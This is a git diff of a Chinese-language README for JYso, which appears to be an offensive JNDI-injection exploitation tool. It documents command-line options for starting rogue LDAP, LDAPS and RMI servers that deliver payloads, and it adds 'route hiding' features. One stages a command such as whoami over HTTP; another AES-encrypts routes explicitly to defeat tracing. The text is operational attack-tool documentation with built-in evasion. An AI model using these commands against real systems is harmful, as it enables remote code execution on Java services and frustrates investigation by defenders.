@@ -1,9 +1,34 @@
-+ 一般启动示例
+# 启动参数
+
+使用 ```java -jar JYso-[version].jar -j -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
+
+```
+Usage: java -jar JYso-[version].jar -j [options]
+  Options:
+  * -i,  --ip         Local ip address  (default: 0.0.0.0)
+    -lPs, --ldapsPort Ldaps bind port (default: 1669)
+    -rP,  --rmiPort    rmi bind port (default: 1099)
+    -lP,  --ldapPort   Ldap bind port (default: 1389)
+    -hP,  --httpPort   Http bind port (default: 3456)
+    -u,   --user       ldap bound account
+    -p,   --PASSWD     ldap binding password
+    -v,   --version    Show version
+    -ga,  --gadgets   Show gadgets
+    -tP,  --TLSProxy  TLS port forwarding
+    -kF,  --keyFile   Path to the TLS private key file
+    -cF,  --certFile  Path to the TLS certificate file
+    -ak,  --AESkey    AES+BAse64 decryption of routes (default: 123)
+    -c,   --command    RMI this command
+    -he,  --help      Show this help
+    -j,   --jndi        starter
+```
+
+# 一般启动
 ```
 java -jar JYso-[version].jar -j -i 127.0.0.1
 ```
 
-+ 使用ldaps协议
+# 使用ldaps协议
 
 这里的cert.pem和key.pem需要是一个合法的TLS证书，使用`certbot`或者[ssl for free](https://www.sslforfree.com/)这种在线服务上申请即可
 
@@ -11,12 +36,16 @@ java -jar JYso-[version].jar -j -i 127.0.0.1
 java -jar JYso-[version].jar -j -i 127.0.0.1 -tP -cF "cert.pem" -kF "key.pem"
 ```
 
-+ 需要账号密码认证的情况下
+# 需要账号密码认证的情况下
 ```shell
 java -jar JYso-[version].jar -j -i 127.0.0.1 -u "dc=ex" -p "123456"
 ```
 
-+ 对于BCEL这种超长请求，可以从http处取参，来减少请求长度
+# 路由隐藏
+
+## HTTP隐藏
+
+对于BCEL这种超长请求，可以从http处取参，来减少请求长度
 
 先发http请求参数，在发jndi payload
 ```
@@ -27,6 +56,8 @@ http://127.0.0.1:3456/setPathAlias?a=whoami
 ```
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230705100008.png)
+
+## AES加密隐藏
 
 + 对路由加密反溯源，启动时需要把 AESkey 加上
 ```
